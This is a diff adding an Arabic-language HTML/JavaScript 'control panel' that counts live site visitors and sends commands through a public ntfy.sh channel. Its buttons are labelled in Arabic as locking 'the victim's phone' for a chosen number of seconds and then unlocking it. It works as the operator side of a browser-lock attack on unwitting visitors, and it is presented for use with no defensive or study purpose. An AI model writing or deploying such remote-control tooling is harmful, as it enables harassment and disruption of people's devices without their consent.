@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>لوحة التحكم - التحكم بالزوار</title>
+  <style>
+    body { background: #0a0f0d; color: #e8f5e9; font-family: "Courier New", monospace; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; padding: 10px; }
+    .box { background: #111814; border: 1px solid #1f2b25; padding: 20px; border-radius: 15px; width: 100%; max-width: 340px; text-align: center; box-shadow: 0 0 20px rgba(0,255,136,0.15); }
+    h2 { margin-top: 0; color: #00ff88; font-size: 1.4rem; }
+    .stat { background: #060a08; border: 1px solid #1f2b25; padding: 12px; border-radius: 10px; margin: 12px 0; font-size: 14px; color: #7fa38c; }
+    .stat span { font-size: 22px; font-weight: bold; color: #00ff88; display: block; margin-top: 5px; }
+    label { display: block; text-align: right; color: #7fa38c; font-size: 0.85rem; margin-top: 10px; margin-bottom: 5px; }
+    select, button { width: 100%; padding: 12px; font-size: 16px; font-weight: bold; border-radius: 10px; cursor: pointer; margin-top: 5px; font-family: inherit; box-sizing: border-box; }
+    select { background: #060a08; color: #00ff88; border: 1px solid #1f2b25; text-align: center; }
+    button { border: 0; transition: 0.3s; }
+    .btn-lock { background: #ff3b5c; color: white; margin-top: 15px; }
+    .btn-unlock { background: #00b35f; color: #031009; }
+    .btn-lock:hover { background: #ff1a40; }
+    .btn-unlock:hover { background: #00ff88; }
+    .status { margin-top: 15px; font-size: 12px; color: #7fa38c; }
+  </style>
+</head>
+<body>
+
+<div class="box">
+  <h2>⚙️ لوحة تحكم شيـكو</h2>
+  
+  <div class="stat">
+    الزوار المتواجدين حالياً:
+    <span id="visitors">0</span>
+  </div>
+
+  <label for="lockDuration">اختر مدة قفل الهاتف:</label>
+  <select id="lockDuration">
+    <option value="15">15 ثانية</option>
+    <option value="20" selected>20 ثانية</option>
+    <option value="30">30 ثانية</option>
+    <option value="60">دقيقة واحدة (60 ثانية)</option>
+    <option value="120">دقيقتين (120 ثانية)</option>
+  </select>
+
+  <button class="btn-lock" onclick="sendLockCommand()">🔒 قفل هاتف الضحية الآن</button>
+  <button class="btn-unlock" onclick="sendCommand('UNLOCK')">🔓 فتح الموقع فوراً</button>
+
+  <div class="status" id="msg">الحالة: جاهز للتحكم</div>
+</div>
+
+<script>
+  const CHANNEL = "shiko_site_control_998877";
+  let visitorCount = 0;
+
+  function sendLockCommand() {
+    const duration = document.getElementById('lockDuration').value;
+    document.getElementById('msg').innerText = `جاري إرسال أمر القفل (${duration} ثانية)...`;
+    
+    fetch(`https://ntfy.sh/${CHANNEL}`, {
+      method: 'POST',
+      body: JSON.stringify({ cmd: "LOCK_TIMED", time: parseInt(duration) })
+    }).then(() => {
+      document.getElementById('msg').innerText = `✅ تم قفل هاتف الضحية لمدة ${duration} ثانية!`;
+    });
+  }
+
+  function sendCommand(cmd) {
+    document.getElementById('msg').innerText = "جاري تنفيذ الأمر...";
+    fetch(`https://ntfy.sh/${CHANNEL}`, {
+      method: 'POST',
+      body: JSON.stringify({ cmd: cmd })
+    }).then(() => {
+      document.getElementById('msg').innerText = "✅ تم فتح الموقع للجميع!";
+    });
+  }
+
+  const eventSource = new EventSource(`https://ntfy.sh/${CHANNEL}_users/sse`);
+  eventSource.onmessage = function(event) {
+    try {
+      const data = JSON.parse(event.data);
+      if (data.message === "ENTER") {
+        visitorCount++;
+        document.getElementById('visitors').innerText = visitorCount;
+      } else if (data.message === "LEAVE" && visitorCount > 0) {
+        visitorCount--;
+        document.getElementById('visitors').innerText = visitorCount;
+      }
+    } catch(e) {}
+  };
+</script>
+
+</body>
+</html>
